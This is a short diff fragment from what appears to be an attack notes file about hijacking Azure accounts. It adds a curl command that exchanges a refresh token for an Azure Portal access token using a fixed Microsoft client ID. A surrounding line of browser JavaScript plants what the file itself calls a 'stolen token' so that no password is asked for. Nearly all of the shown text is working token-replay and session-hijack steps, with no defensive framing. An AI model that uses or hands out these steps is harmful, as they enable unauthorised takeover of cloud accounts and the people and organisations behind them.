@@ -54,6 +54,15 @@ curl -H "Authorization: Bearer $NEW_TOKEN" "https://management.azure.com/subscri
 `curl -H "Authorization: Bearer $TOKEN222" \`
 `"https://management.azure.com/tenants?api-version=2020-01-01"`
 
+
+
+# This swaps the Signup token for a Portal token
+curl -X POST https://login.microsoftonline.com/common/oauth2/v2.0/token \
+  -d "grant_type=refresh_token" \
+  -d "client_id=c44b4083-3bb0-49c1-b47d-974e53cbdf3c" \
+  -d "refresh_token=[PASTE_YOUR_REFRESH_TOKEN_HERE]" \
+  -d "scope=https://management.core.windows.net//.default"
+
                                                                                                                                                                                        
 // This tells the browser to use your stolen token instead of asking for a password
 var token = "[PASTE_NEW_ACCESS__FROM_CURL]";
